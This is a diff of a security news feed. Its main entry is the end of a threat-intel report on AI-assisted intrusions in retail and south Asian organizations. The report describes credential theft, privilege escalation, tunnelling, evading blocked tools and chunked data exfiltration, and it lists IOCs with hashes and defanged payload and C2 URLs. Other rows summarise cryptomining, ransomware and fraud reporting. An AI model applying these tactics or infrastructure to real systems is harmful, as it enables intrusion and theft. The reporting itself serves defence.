-They took database passwords from the sites' configuration files, logged in to a remote database server that held about 20 databases, including tables of cryptocurrency wallets, money transfers and payouts, and created scheduled tasks with names designed to look like system health checks. They also tried to take full control of the server using a public exploit for a 2022 Windows vulnerability (CVE-2022-21882).
-
-When security software blocked the download, they retried in five different ways within about 90 seconds. The wallet and payout tables suggest that the attackers were financially motivated.
-
-Linked cases in south Asia
-
-Three more attacks, at organizations that appear to be in south Asia, shared tools, infrastructure or both. At the first organization, on September 20, 2026, attackers spent about two hours on a compromised web server testing which methods would let them download and run code and marked each success with a short word such as PSOK or MSHTAOK. They then downloaded a malicious program disguised as a Windows system file (svchost.exe) from a web domain. Over four days of sessions, from September 18 to 22, they also shut down security software, raised their privileges and set up daily persistence.
-
-An attack on a second organization used a staging server and download domain that were also used in the first attack. Two web servers were compromised, with marker words such as WEBSHELL_OK, showing which steps had worked. On one machine the attackers ran 290 commands in 28 minutes, with 44 percent of the gaps between them a second or less. When a privilege escalation tool was blocked, they rebuilt it on the machine within about 10 minutes. They installed a custom backdoor program as a Windows service on one server and hid another inside an application folder on the other. The aim in both cases appears to have been lasting, high-level control of the servers, but the motive is unclear.
-
-At the third organization, the earliest activity, on September 2, came through the SQL Server database service. The attackers set up scheduled tasks to keep their access, copied the system's stored password data, and created a hidden tunnel using a Tailscale-like tool that they renamed after security software blocked it. They then sprayed passwords against an external database server and stole a spreadsheet whose name suggests it held application security details, by encoding it and printing it out in chunks.
-
-The commands ran about a second apart in sessions roughly three hours apart, with labelled sections and numbered scripts, and the access was still active in early October. The motive for these attacks is unclear.
-
-Common trends
-
-Many cases followed a similar sequence: command execution through a web shell or SQL Server, a privilege escalation tool from the Potato family such as PrintSpoofer, GodPotato or EfsPotato, registry hive dumps and, in some, a tunnelling tool such as Chisel. In all cases, AI supplied no new techniques or tactics, only a new way of meeting objectives.
-
-AI increased the speed and persistence of the attacks. After a block, attackers renamed or rebuilt their tools within seconds or minutes. One rebuilt an exploit in about 10 minutes, another swapped tool and file names within about 10 seconds of a block, and in the retail attack the second build of the process-tree-breaking tool arrived about 75 minutes after the first was blocked.
-
-The degree of human involvement varied. In the retail attack, the gap between scripts never fell below seven seconds, which suggested an operator relaying output between an AI tool and the web shell. Several other attacks showed median gaps of about one second and sessions that recurred about every three hours, which look more like automation. In most cases, the evidence could not show whether an operator was in the loop.
-
-Protection
-
-For the latest protection updates, please visit the Symantec Protection Bulletin.
-
-If an IOC is malicious and the file is available to us, Symantec Endpoint products will detect and block that file.
-
-Indicators of Compromise
-
-File indicators
-
-54fb493822bcd832f7b2256015f13e3dfde815e1931e7fd39a90ea8ad3fdbd0a – server.ps1 (AES–encrypted PowerShell reverse shell)
-
-a6579b16f895cf9ac4c31ba20606f2ad1ac4d1458e95c296da2afc1039881513 – bdreinit.exe (Legitimate Bitdefender executable used for side–loading)
-
-9c866c403e6bd5778fa3788cac9aac39aab1bf2d18a22c9999a4c27e30c0abf3 – log.dll (Malicious DLL)
-
-e95a265bf220a4330f77f842b3eeed8b1ed8c61f51d7e3f2fd33bac14b6b26af – log.dll (Malicious DLL)
-
-c21e4fb40f871e418def63a5cdf3603ed4c3c6d1b218710db8ba45538b66fa01 – Malicious DLL
-
-6500890307f3860899f96452fea3effde777e6fcf369dc1e8861bdb65836d55e – ask.exe (Legitimate G DATA signed executable used for side–loading)
-
-7265d69dd8d8939dc888ce5f05190ce200ee2660f928f3b84f60e6a7b3383205 – ask.dll (Malicious DLL)
-
-3d79628bf7804dbf17e7b396ecd62ebf5d66518940c6d23daccf59a20953438a – BreakChainCs.exe (Process-tree-breaking launcher)
-
-f042d705e1de3b5f9b8161ff59aa3ff80c684f5aaeac42be589a579ab1c7cf51 – BreakChain launcher
-
-5db5e7f655c4ee94411df8110d1b6d02bb15574ac199fa7a553ce6c3cb25bf03 – ch.exe (Chisel tunnelling tool)
-
-f8b67854d119da08c704b78f7c9fae0501417f5e63ffece86d2e811f1c7dea68 – Yuze reverse proxy
-
-ef7c23619cf9293002fbe4f50147e806de0168cf186ca01fea2e113dc2eb1dce – DNS–over–HTTPS backdoor
-
-b739635832c7f7f2be4821982980d2977165a2c8226f5912e6431db8c0cf6eea – DNS–over–HTTPS backdoor
-
-0241f569f4ce1bf0f2470867d6ba40f23f78d4d3ee2fbc423c91f3b591f446bc – DNS–over–HTTPS backdoor
-
-c9a5e9799f2844a71d0085697b3c2adb5528f4b9516146826193ddbe4d89423c – Privilege escalation tool
-
-fad5dc8987df3206fdc50d0f4889bee06721d54a373bdc2f5545ba560562647e – Privilege escalation tool
-
-2b7ed8dc34a83430029764d64f81c8f42e19c81fe923742558c96799a34dcf19 – Sandbox–evasion test utility
-
-7c8eb7d23337536ed2aec14f1425c2fcd13976a4390cfecf653533e6a3bd87c4 – test.ps1 (Seen in an earlier intrusion at a different organization)
-
-7e866f007b8e42b0888c922c290c92d4f5f285089865a8e62788a9b4409e2bcf – rollback.exe (Seen in an earlier intrusion at a different organization)
-
-935c1861df1f4018d698e8b65abfa02d7e9037d8f68ca3c2065b6ca165d44ad2 – Suspicious file
-
-ba4038fd20e474c047be8aad5bfacdb1bfc1ddbe12f803f473b7918d8d819436 – Suspicious file
-
-deabe064a12641c4e95d4b133746f148d8ed4bcffd1dfe9ce1b6621dde2aa774 – Suspicious file
-
-d92f20d73ade9a6134bec960aed0c02873e19cd03d707c85064c73ce0f852104 – Suspicious file
-
-bcccfca65602e2691e25e8590a7029fa40712e05eac8bf203f3f5dc900b31ad4 – Suspicious file
-
-9b077fc464d9a4a2e6b227e61eae8a759de13b728e7cd2f06563a1af0de93d19 – Suspicious file
-
-59e51c54cf3ac4d375de96a358c15bc125fe5453ee29cf923276c429097b9eac – Suspicious file
-
-330e9314bd39898984e52e2e3cc01e84c9c4c95f5bc467cf5bc75cd539dd0438 – Suspicious file
-
-2be9c2222cb177747f58f2ccb224a85879f1c2ffb0240e0b8968536d320b8edf – Suspicious file
-
-1df54c1c5ee76f2f8f962963df3962f1a688806631da01d0e5ce85b817a5e2f7 – Suspicious file
-
-11b26168927a622ddc3beb592edc3bf476b897a360cbab36ad3ef0039068dd67 – Suspicious file
-
-1f8565e14f8bcde3eb48a6676596d0cd8b7cc3c12d903f97b0e0b3ac8725c17c – Suspicious file
-
-d376e01930adabbe40634b8b16664a088d8bec2dc99aa88c16db9d302e45aaf5 – Suspicious file
-
-642ea33ddf7eba3043cf7b567ccffe57d6671f640e7734072f02975dfa44d893 – Suspicious file
-
-5ee783076e9c8b3830d8e2dccda9abf65be81a0b8dfc281ff12188f7607f1d38 – Suspicious file
-
-dac237636f2fb1e44e28117999e77fc42a53d3b59b80cfb84928452ffe561793 – Suspicious file
-
-76adf3141ccd877d98c85dbb7f6f227e70f71e8158392ac9797927260dd2faa3 – Suspicious file
-
-5666332a66b1fb46bfbc7e076b21a8081f22931f5688686550d42bcec6aa3207 – Suspicious file
-
-2ffe8c6910d08072ccb8fef133a4570c6a085289b669373b1b508bd294fe9b23 – Suspicious file
-
-717319bc981c2b8f76907e2985f363540cb286f68aff0c75a5841eec2d0c9b04 – Suspicious file
-
-7e9b60d021067dfe22b28783162ce9f55c2ccce7d221cadbf1f0f155dca6779e – Suspicious file
-
-9b7b2dadba43634e8f6b38f612287865800b6c790e83a69211da55434c26a74a – Suspicious file
-
-318ce2ca913ff8297f23886a6d6640f28f63ba2bb62c0c6897972265d71e1407 – Suspicious file
-
-Network IOCs
-
-204[.]194[.]49[.]129 – Payload staging server (Port 8080)
-
-166[.]0[.]25[.]106 – server.ps1 and filemanager.asp host; C2 (Port 443)
-
-154[.]81[.]37[.]136 – server.ps1 host
-
-155[.]254[.]22[.]215 – Egress test target; named as an AI console in public reporting
-
-108[.]165[.]20[.]205 – Later staging server (port 8080)
-
-103[.]142[.]103[.]225 – Seen in an earlier intrusion at a different organization
-
-176[.]97[.]117[.]157
-
-103[.]79[.]79[.]191 – Yuze cluster
-
-103[.]79[.]79[.]120 – Yuze cluster (port 8088)
-
-8[.]219[.]82[.]21 – Yuze cluster
-
-43[.]208[.]224[.]101 – Yuze cluster
-
-hxxp://154[.]81[.]37[.]136/server.ps1
-
-hxxp://166[.]0[.]25[.]106/server.ps1
-
-hxxp://166[.]0[.]25[.]106/filemanager.asp
-
-hxxp://204[.]194[.]49[.]129:8080/log.dll
-
-hxxp://204[.]194[.]49[.]129:8080/log.txt
-
-hxxp://204[.]194[.]49[.]129:8080/bdreinit.exe
-
-hxxp://204[.]194[.]49[.]129:8080/ASK.exe
-
-hxxp://204[.]194[.]49[.]129:8080/qwdajhsd.asp
-
-hxxp://108[.]165[.]20[.]205:8080/sqlrun2.ps1
-
-hxxp://103[.]79[.]79[.]191/yuze
-
-hxxp://8[.]219[.]82[.]21/yuze–Windows–X64.exe"
 05f2e6e04f75,05f2e6e04f75,2026-11-12 10:48 UTC,"Attacks, Breaches & Threat Intel",Elastic Security,Elastic Security Labs,Endpoint Security; Server & Workload Protection,Article,0% GPU utilization: How SANSAR hides Linux cryptomining,https://www.elastic.co/security-labs/threat-command/sansar-linux-cryptomining-malware,"Elastic Security Labs is tracking REF3364, a Linux cryptomining intrusion that combines custom malware with publicly available miners","Elastic Security Labs is tracking REF3364, a Linux cryptomining intrusion that combines custom malware with publicly available miners. The toolkit includes SANSAR, a Rust orchestrator that receives commands over Tor (The Onion Router) used to manage CPU and GPU miners.
 
 The threat actor also deployed a kernel rootkit to hide selected processes and files, an NVIDIA Management Library (NVML) wrapper to falsify GPU readings, and a separate backdoor named netns. This backdoor retrieves its C2 address from an Ethereum smart contract before connecting to the server directly.
@@ -34362,8 +33782,8 @@ Maersk hasn’t experienced a serious cyber incident since the NotPetya campaign
 
 Image credit: Mariusz Bugno / Shutterstock.com"
 e1111e87cbfe,13d7df44cf0d,2026-11-12 08:00 UTC,"Attacks, Breaches & Threat Intel",NCC Group,Google News: NCC Group,Endpoint Security; Threat Intelligence,Article,Qilin Ransomware Gang Leader Allegedly Identified as 36-Year-Old Russian Man,https://news.google.com/rss/articles/CBMiYEFVX3lxTE0tU3VBWmlpMktsRVRjMkNRSm8tOE1LX2h6bTJ1dElvUWwyUG5RaHFMWlRXOTh5eTZSRk9udk1SQjFVek4yZlIzbng0THF3NnQwTFU3T1BVTXplQkRIT0xELdIBZkFVX3lxTE5BM1lHdmpSTHdSaUVtcC1sYk9wQ0JNa1RaSGZKOUdURzQ2QUxZbTdHSGlhNWxIeVZxems3TFl3b05XX1dqbGsyS2xReWpHMFN6dHBtX1c5YjRkcnlVVjNZNlRrNXJldw?oc=5,,
-a34467ad4bf0,a34467ad4bf0,2026-11-12 08:00 UTC,"Attacks, Breaches & Threat Intel",Secureworks,Google News: Trellix,Endpoint Security,Article,Top 13 Ransomware Protection Companies: Who Actually Wins After the $43.9B Mega-Deal?,https://news.google.com/rss/articles/CBMid0FVX3lxTE1GeGs5YURfQkpvdVkzUjBsU19HUjRfLU83WHRabW93eHpBUXdqZjZ4MWo3VlRydldFNGNldUNQRXRaQlFhZ1dhVmw4NTNjQUVxaUdYTkJ1Sld1U0hfVnZ3eDlmWDFQYU1TNmRqMVpVWEgwOXEwZFhj?oc=5,,
 b84d66e459c0,f4f3c6b93ae5,2026-11-12 08:00 UTC,"Attacks, Breaches & Threat Intel",WWT,Google News: WWT,N/A,Article,Illumio Puts Breach Containment at the Centre of AI Resilience with WWT’s ARMOR,https://news.google.com/rss/articles/CBMixAFBVV95cUxNOEx4WllaQmtXb1RvcnRrS0lwVWNGbUQ3TXNLaXh3NkhhWXdEMjIzLVVZQVVac2ZIMDNYelQxOGNVUzFsM3VBbTByQXQtQ0NQelZPVlI1RGRfQ0RfYTBhOTFfVExoYW1IcTRrWVN2YTRzLTUzX2tMRF9nRVFQSXowSnV3UTNnOEh1M3d0cTFNd2FpYkJENGZRcXRGalpxeG9Ud0g4cktVSWlmUWp4a3ZjdmduTUo2NXpHbkFXOEtqYVBnN3JI?oc=5,,
+a34467ad4bf0,a34467ad4bf0,2026-11-12 08:00 UTC,"Attacks, Breaches & Threat Intel",Secureworks,Google News: Trellix,Endpoint Security,Article,Top 13 Ransomware Protection Companies: Who Actually Wins After the $43.9B Mega-Deal?,https://news.google.com/rss/articles/CBMid0FVX3lxTE1GeGs5YURfQkpvdVkzUjBsU19HUjRfLU83WHRabW93eHpBUXdqZjZ4MWo3VlRydldFNGNldUNQRXRaQlFhZ1dhVmw4NTNjQUVxaUdYTkJ1Sld1U0hfVnZ3eDlmWDFQYU1TNmRqMVpVWEgwOXEwZFhj?oc=5,,
 ee95a30174d1,ee95a30174d1,2026-11-12 00:00 UTC,"Attacks, Breaches & Threat Intel",,Cofense Blog,AI Security; Email and Collaboration Security,Article,Cofense Advances AI-Driven Phishing Defense with Adaptive Classification and Automation,https://cofense.com/blog/cofense-advances-ai-driven-phishing-defense-with-adaptive-classification-and-automation,"Unlike static AI models, Cofense’s enhanced AI combines the power of its globally trained phishing detection models with AI trained on an organization’s own analyst decisions...","Enhanced AI Classification Engine in Cofense Triage learns from analyst decisions and enables automated processing of high-confidence email classifications
 
 LEESBURG, Va., November 12, 2026 – Cofense, the leader in AI-driven post-perimeter phishing defense, today announced enhancements to its Phishing Defense Platform with an updated AI Classification Engine (AICE) within its Phishing Remediation solution. AICE uses customer-trained AI to classify reported emails based on an organization's unique categories and enables automated processing of high-confidence decisions. This helps security teams reduce manual triage, accelerate phishing response, and free analysts to focus on complex threats that require human expertise.
@@ -37434,8 +36854,8 @@ The group is now trying to launder the stolen funds by creating meme coins to di
 “The launderers' tokens are made to be used once and thrown away. Nobody outside the laundering operation buys them, and their price is whatever the launderers choose to set. That makes them useful as a container, allowing stolen funds to go in on one side of a liquidity pool and come out on the other.”
 
 Image credit: miss.cabul / Shutterstock.com"
-95cb0a354414,95cb0a354414,2026-11-10 08:00 UTC,"Attacks, Breaches & Threat Intel",Trellix,Google News: Trellix,N/A,Article,"AI-powered hacking demands response within minutes, cybersecurity experts warn",https://news.google.com/rss/articles/CBMiY0FVX3lxTE5OcmE5ZFZpZUNzRUJoZ1RYcGZ5LTVSU1UwZklBMDN3SHB6a3Iyb2ItVzNpTDlfd2s0dFQtanJHa3JoN0lxYWlZTm03R2JRaThhem03MW81TnhRUHEtb2tJaW9ycw?oc=5,,
 5f5143273710,f4f3c6b93ae5,2026-11-10 08:00 UTC,"Attacks, Breaches & Threat Intel",WWT,Google News: WWT,N/A,Article,Illumio Puts Breach Containment at the Center of AI Resilience with WWT’s ARMOR,https://news.google.com/rss/articles/CBMiggFBVV95cUxQeEdWRW9kak94S2JhYUpBTDlsY1lIY29wcmthMTE0WlZmVFF3dWIweU1JM2RhODNYbFRjV2xHa3NYMDJQb1dhM1I4dTdzdWRkWXZMdWFkRXNfWDFWZ2Itb09fano0OWk0M3F4bTJuN1VEN0xnVXNTS1FqbHhQZURzS2tB?oc=5,,
+95cb0a354414,95cb0a354414,2026-11-10 08:00 UTC,"Attacks, Breaches & Threat Intel",Trellix,Google News: Trellix,N/A,Article,"AI-powered hacking demands response within minutes, cybersecurity experts warn",https://news.google.com/rss/articles/CBMiY0FVX3lxTE5OcmE5ZFZpZUNzRUJoZ1RYcGZ5LTVSU1UwZklBMDN3SHB6a3Iyb2ItVzNpTDlfd2s0dFQtanJHa3JoN0lxYWlZTm03R2JRaThhem03MW81TnhRUHEtb2tJaW9ycw?oc=5,,
 d7dcf5614d18,d7dcf5614d18,2026-11-10 00:00 UTC,"Attacks, Breaches & Threat Intel",Recorded Future,Recorded Future,Network Security,Article,"DoppelCart Fraud Network Grows to More Than 250,000 Domains",https://www.recordedfuture.com/blog/doppelcart-fraud-network-grows-domains,"According to subsequent reporting by Malwarebytes and BleepingComputer, fraudulent checkout pages transmit shoppers’ personal and payment information to attacker-controlled...","Summary
 
 This article examines DoppelCart, a large-scale shopping fraud network encompassing approximately 261,700 suspected domains identified by Recorded Future. These fraudulent storefronts copy legitimate retailers’ branding and product listings to deceive shoppers into disclosing personal and payment information, with some also capturing bank-issued verification codes to authorize fraudulent transactions. This research highlights the network’s widespread impersonation of US brands, evolving hosting infrastructure, and use of shared payment-routing configurations and the Medusa e-commerce platform. With approximately 40% of observed DoppelCart websites remaining active, understanding these patterns can help retailers identify brand impersonation and help consumers recognize fraudulent shopping sites.
